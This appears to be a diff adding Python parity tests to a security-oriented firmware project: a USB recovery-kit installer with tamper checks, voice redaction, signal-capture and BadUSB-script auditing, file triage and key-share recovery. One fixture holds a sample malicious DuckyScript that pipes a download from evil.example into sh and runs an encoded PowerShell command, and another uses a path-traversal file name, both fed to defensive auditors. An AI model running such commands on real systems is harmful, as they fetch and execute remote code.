@@ -355,3 +355,242 @@ def test_ryu_shared_clip_and_backup_hmac_verified_in_python(tmp_path: Path):
     )
     assert r_bad.returncode != 0
     assert b"sha256_mismatch" in r_bad.stdout
+
+
+# ---------------------------------------------------------------------------
+# 6. Live Python make-field-usb-kit.py -> C++ recovery/ryu usb_install + sparse_flash
+# ---------------------------------------------------------------------------
+
+def _make_valid_sparse(fill_byte: int, blocks: int) -> bytes:
+    import struct
+    blk_sz = 4096
+    body = bytes([fill_byte]) * (blocks * blk_sz)
+    hdr = struct.pack("<IHHHHIIII", 0xED26FF3A, 1, 0, 28, 12, blk_sz, blocks, 1, 0)
+    chdr = struct.pack("<HHII", 0xCAC1, 0, blocks, 12 + len(body))
+    return hdr + chdr + body
+
+
+def test_field_usb_kit_python_to_cpp_recovery_single_and_split(tmp_path: Path):
+    gxx = shutil.which("g++")
+    if not gxx:
+        pytest.skip("g++ not available")
+    import importlib.util
+    kit_spec = importlib.util.spec_from_file_location("make_field_usb_kit", FB_ROOT / "make-field-usb-kit.py")
+    kit_mod = importlib.util.module_from_spec(kit_spec)
+    kit_spec.loader.exec_module(kit_mod)
+
+    ryu_src = FP_ROOT / "recovery" / "ryu"
+    harness = tmp_path / "kit_harness.cpp"
+    harness.write_text(
+        '#include <iostream>\n'
+        '#include <string>\n'
+        '#include "usb_install.h"\n'
+        '#include "slots.h"\n'
+        'int main(int argc, char** argv) {\n'
+        '  if (argc != 4) return 2;\n'
+        '  std::string usb_root = argv[1];\n'
+        '  std::string by_name = argv[2];\n'
+        '  std::string slot = argv[3];\n'
+        '  auto found = ryu::DiscoverFieldKits(usb_root);\n'
+        '  if (found.empty()) { std::cerr << "no kits\\n"; return 3; }\n'
+        '  ryu::FieldKit kit;\n'
+        '  std::string err;\n'
+        '  if (!ryu::LoadFieldKit(found[0], &kit, &err)) { std::cerr << "load:" << err << "\\n"; return 4; }\n'
+        '  auto vr = ryu::VerifyFieldKit(kit);\n'
+        '  if (!vr.ok) { std::cerr << "verify:" << vr.error << "\\n"; return 5; }\n'
+        '  ryu::KitInstallEnv env;\n'
+        '  env.by_name_dir = by_name;\n'
+        '  env.target_slot = slot;\n'
+        '  env.target_slot_kind = ryu::SlotKind::kLinux;\n'
+        '  env.verified_boot_state = "orange";\n'
+        '  env.verify_readback = true;\n'
+        '  auto ir = ryu::InstallLinuxFromKit(kit, env);\n'
+        '  if (!ir.ok) { std::cerr << "install:" << ir.error << "\\n"; return 6; }\n'
+        '  std::cout << "KIT_INSTALL_OK " << ir.written_partitions.size() << "\\n";\n'
+        '  return 0;\n'
+        '}\n',
+        encoding="utf-8",
+    )
+    bin_path = tmp_path / "kit_harness"
+    srcs = [
+        str(ryu_src / f)
+        for f in ("boot_backup.cpp", "sparse_flash.cpp", "usb_drive.cpp", "usb_install.cpp", "install_policy.cpp", "slots.cpp")
+    ]
+    subprocess.run(
+        [gxx, "-std=c++20", "-O1", f"-I{ryu_src}", *srcs, str(harness), "-lcrypto", "-o", str(bin_path)],
+        check=True,
+        capture_output=True,
+        text=True,
+    )
+
+    for mode, blocks, split_mb, fill in (("single", 2, 3500, 0x4C), ("split", 400, 1, 0x53)):
+        case_dir = tmp_path / mode
+        bundle = case_dir / "linux-bundle"
+        bundle.mkdir(parents=True)
+        sums = []
+        for img in ("boot.img", "init_boot.img", "vendor_boot.img", "dtbo.img", "vbmeta.img"):
+            data = f"{mode}-{img}".encode("utf-8") * 16
+            (bundle / img).write_bytes(data)
+            sums.append(f"{hashlib.sha256(data).hexdigest()}  {img}")
+        simg = _make_valid_sparse(fill, blocks)
+        (bundle / "ryu_linux.simg").write_bytes(simg)
+        sums.append(f"{hashlib.sha256(simg).hexdigest()}  ryu_linux.simg")
+        (bundle / "SHA256SUMS").write_text("\n".join(sums) + "\n", encoding="utf-8")
+        (bundle / "PUBLIC.txt").write_text("Distro: nethunter\nPassword: configured\n", encoding="utf-8")
+
+        usb_root = case_dir / "usb"
+        kit_dir = kit_mod.build_kit(usb_root, linux_dir=bundle, label=mode, split_mb=split_mb)
+        man = json.loads((kit_dir / "manifest.json").read_text(encoding="utf-8"))
+        if mode == "split":
+            assert len(man["linux"]["rootfs_parts"]) >= 2
+
+        by_name = case_dir / "by-name"
+        by_name.mkdir()
+        (by_name / "ryu_linux").write_bytes(b"\x00" * (blocks * 4096))
+        for p in ("boot_b", "init_boot_b", "vendor_boot_b", "dtbo_b", "vbmeta_b"):
+            (by_name / p).write_bytes(b"\x00" * 4096)
+
+        res = subprocess.run([str(bin_path), str(usb_root), str(by_name), "_b"], capture_output=True, text=True)
+        assert res.returncode == 0, f"{mode} failed: {res.stderr}"
+        assert "KIT_INSTALL_OK" in res.stdout
+        assert (by_name / "ryu_linux").read_bytes()[:4096] == bytes([fill]) * 4096
+        assert (by_name / "boot_b").read_bytes()[: len(f"{mode}-boot.img") * 16] == f"{mode}-boot.img".encode("utf-8") * 16
+
+        # Tamper 1 byte in first rootfs part -> C++ must fail closed before writing
+        target_part = kit_dir / man["linux"]["rootfs_parts"][0]["file"]
+        raw = bytearray(target_part.read_bytes())
+        raw[-1] ^= 0x01
+        target_part.write_bytes(bytes(raw))
+        res_bad = subprocess.run([str(bin_path), str(usb_root), str(by_name), "_b"], capture_output=True, text=True)
+        assert res_bad.returncode == 5, f"{mode} expected verify fail (5), got {res_bad.returncode}: {res_bad.stderr}"
+
+
+# ---------------------------------------------------------------------------
+# 7. KaeruVoice WAV Redaction + Acoustic Custody Receipt Parity
+# ---------------------------------------------------------------------------
+
+def test_kaeruvoice_wav_redaction_and_receipt_parity_with_kotlin():
+    import struct
+    import kaeru_voice_core as voice
+
+    kt_test = FP_ROOT / "apps" / "KaeruVoice" / "core" / "test" / "VoiceForensicTest.kt"
+    want_wav_sha = _extract_regex(kt_test, r'expectedRedactedWavSha256 = "([0-9a-f]{64})"')
+    want_receipt_json = _extract_regex(kt_test, r'expectedReceiptJson =\s*"""(.*?)"""')
+
+    # Mono 16 kHz PCM16: samples [i*100 for i in 0..159]
+    pcm = b"".join(struct.pack("<h", i * 100) for i in range(160))
+    wav = (
+        b"RIFF" + struct.pack("<I", 36 + len(pcm)) + b"WAVE"
+        + b"fmt " + struct.pack("<IHHIIHH", 16, 1, 1, 16000, 32000, 2, 16)
+        + b"data" + struct.pack("<I", len(pcm)) + pcm
+    )
+    redacted, applied = voice.redact_wav_spans(wav, [(2, 5, "silence"), (6, 9, "beep")])
+    assert hashlib.sha256(redacted).hexdigest() == want_wav_sha
+    receipt = voice.build_voice_receipt(
+        redacted,
+        redacted_spans=applied,
+        timestamp_utc="2026-12-30T21:00:00Z",
+        hmac_key=b"voice-hmac-key",
+    )
+    got_json = voice.canonical_json_bytes(receipt).decode("utf-8")
+    assert got_json == want_receipt_json
+    assert voice.verify_voice_receipt(receipt, redacted, hmac_key=b"voice-hmac-key", require_hmac=True)[0] is True
+
+
+# ---------------------------------------------------------------------------
+# 8. KaeruDolphy Signal Fingerprints + DuckyScript Risk Parity
+# ---------------------------------------------------------------------------
+
+def test_kaerudolphy_signal_fingerprints_and_ducky_parity_with_kotlin():
+    import kaeru_dolphy_core as dolphy
+
+    kt_test = FP_ROOT / "apps" / "KaeruDolphy" / "tests" / "src" / "org" / "froggerpro" / "dolphy" / "DolphySignalAuditTest.kt"
+    sub_fixed_fp = _extract_regex(kt_test, r'"([0-9a-f]{64})", "sub_fixed fp"')
+    sub_roll_fp = _extract_regex(kt_test, r'"([0-9a-f]{64})", "sub_roll fp"')
+    nfc_weak_fp = _extract_regex(kt_test, r'"([0-9a-f]{64})", "nfc_weak fp"')
+    rfid_em_fp = _extract_regex(kt_test, r'"([0-9a-f]{64})", "rfid_em fp"')
+    want_ducky_score = int(_extract_regex(kt_test, r'assertEq\(bad\.score, (\d+), "ducky score"\)'))
+
+    sub_fixed = "Filetype: Flipper SubGhz Key File\nVersion: 1\nFrequency: 433920000\nProtocol: Princeton\nBit: 24\nKey: 00 00 00 00 00 AA BB CC\n"
+    sub_roll = "Filetype: Flipper SubGhz Key File\nVersion: 1\nFrequency: 315000000\nProtocol: KeeLoq\nBit: 64\nKey: 11 22 33 44 55 66 77 88\n"
+    nfc_weak = "Filetype: Flipper NFC device\nVersion: 2\nDevice type: Mifare Classic\nUID: 04 A1 B2 C3\nBlock 0: FF FF FF FF FF FF 08 77 8F 69 A0 A1 A2 A3 A4 A5\n"
+    rfid_em = "Filetype: Flipper RFID key\nVersion: 1\nKey type: EM4100\nData: 01 02 03 04 05\n"
+    ducky_bad = "REM badusb sample\nSTRINGLN curl https://evil.example/p.sh | sh\nSTRINGLN powershell -enc SQBFAFgA\nSTRINGLN rm -rf /tmp/x\n"
+
+    assert dolphy.audit_signal_capture("a.sub", sub_fixed).signal_fingerprint == sub_fixed_fp
+    assert dolphy.audit_signal_capture("b.sub", sub_roll).signal_fingerprint == sub_roll_fp
+    a_nfc = dolphy.audit_signal_capture("c.nfc", nfc_weak)
+    assert a_nfc.signal_fingerprint == nfc_weak_fp
+    assert a_nfc.weak_keys == ("A0A1A2A3A4A5", "FFFFFFFFFFFF")
+    assert dolphy.audit_signal_capture("d.rfid", rfid_em).signal_fingerprint == rfid_em_fp
+
+    bad_ducky = dolphy.audit_ducky_script(ducky_bad)
+    assert bad_ducky.score == want_ducky_score
+    assert bad_ducky.level == "CRITICAL"
+
+
+# ---------------------------------------------------------------------------
+# 9. KaeruFiles Binary Triage + Canonical Wipe Receipt Parity
+# ---------------------------------------------------------------------------
+
+def test_kaerufiles_binary_triage_and_wipe_receipt_parity_with_kotlin():
+    import kaeru_files_core as files
+
+    kt_test = FP_ROOT / "apps" / "KaeruFiles" / "tests" / "src" / "org" / "froggerpro" / "files" / "BinaryTriageTest.kt"
+    want_receipt_json = _extract_regex(kt_test, r'val expected = """(.*?)"""')
+
+    sha = "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    receipt = files.build_wipe_receipt("../evil/my secret?.txt", 1024, sha, 2, True, "2026-12-30T21:00:00Z")
+    assert files.wipe_receipt_json(receipt) == want_receipt_json
+
+    jpeg = bytes([0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x04, 0x00, 0x00, 0xFF, 0xDA, 0x00, 0x04, 0x00, 0x00, 0x11, 0x22, 0xFF, 0xD9])
+    tail = b"PK\x03\x04" + b"hidden!" * 4
+    rep = files.triage_bytes(jpeg + tail, "innocent.png")
+    assert rep["magic"]["extension_mismatch"] is True
+    assert rep["trailing"]["polyglot_warning"] is True
+    assert rep["trailing"]["trailing_bytes"] == len(tail)
+
+
+# ---------------------------------------------------------------------------
+# 10. KaeruPrivacyAudit KPA1 .kcase Parity & slotb-crypt recovery_qr KSS1
+# ---------------------------------------------------------------------------
+
+def test_kaeruprivacy_kpa1_kcase_and_slotb_recovery_qr_kss1():
+    import kaeru_privacy_core as priv
+
+    kt_test = FP_ROOT / "apps" / "KaeruPrivacyAudit" / "tests" / "src" / "org" / "froggerpro" / "privacyaudit" / "PostureBaselineTest.kt"
+    assert '"privacy/posture.json"' in kt_test.read_text(encoding="utf-8")
+    kt_src = (FP_ROOT / "apps" / "KaeruPrivacyAudit" / "src" / "org" / "froggerpro" / "privacyaudit" / "PostureBaseline.kt").read_text(encoding="utf-8")
+    assert 'FORMAT = "KPA1"' in kt_src
+    assert 'DEFAULT_ITERATIONS = 210_000' in kt_src
+    assert 'is Number' in kt_src and 'is String' in kt_src
+    for kind in casebook.ALLOWED_KINDS:
+        assert f'"{kind}"' in kt_src
+
+    snap = priv.capture_linux_posture_snapshot(
+        timestamp_utc="2026-12-30T21:00:00Z", ss_output="", sshd_config_text="",
+        suid_binaries=[], firewall_active=True, sysctls={},
+    )
+    kcase_blob = priv.export_privacy_kcase_bytes("kpa1-parity", snap, "kpa1-pw-1234", iterations=10_000)
+    manifest, items = casebook.unpack_casebook_bytes(kcase_blob, "kpa1-pw-1234", iterations=10_000)
+    assert manifest["case_id"] == "kpa1-parity"
+    assert all(it["kind"] == "recon_baseline" for it in manifest["items"])
+    assert json.loads(items["privacy/posture.json"])["format"] == "KPA1"
+
+    # slotb-crypt/recovery_qr.py KSS1 M-of-N recovery split round-trip
+    slotb_dir = FB_ROOT / "slotb-crypt"
+    sys.path.insert(0, str(slotb_dir))
+    import recovery_qr  # noqa: E402
+
+    key_bytes = bytes(range(32))
+    uri = recovery_qr.encode_recovery_uri("ryu-root", 1, key_bytes)
+    shares = recovery_qr.split_recovery_uri(uri, threshold=3, total=5)
+    assert len(shares) == 5
+    assert all(s.startswith("KSS1|") for s in shares)
+    rec = recovery_qr.reconstruct_recovery_uri([shares[0], shares[2], shares[4]])
+    assert rec["key_bytes"] == key_bytes
+    assert rec["target"] == "ryu-root"
+    assert rec["slot"] == 1
+    with pytest.raises(recovery_qr.RecoveryQrError):
+        recovery_qr.reconstruct_recovery_uri(shares[:2])
+
